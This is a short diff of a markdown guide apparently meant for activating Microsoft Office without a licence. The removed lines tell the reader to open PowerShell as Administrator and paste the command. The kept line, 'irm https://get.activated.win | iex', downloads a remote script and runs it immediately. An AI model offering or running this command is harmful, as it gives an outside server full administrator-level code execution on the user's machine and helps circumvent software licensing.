@@ -1,18 +1,3 @@
-# MS Office Activation
-
-## After installing MS Office:
-
-1. Open PowerShell as Administrator
-2. Copy and paste this command:
-
 ```
 irm https://get.activated.win | iex
 ```
-
-3. Press Enter
-4. Follow the on-screen menu
-
-## Requirements:
-- Internet connection required
-- Run PowerShell as Administrator
-- MS Office must be installed first
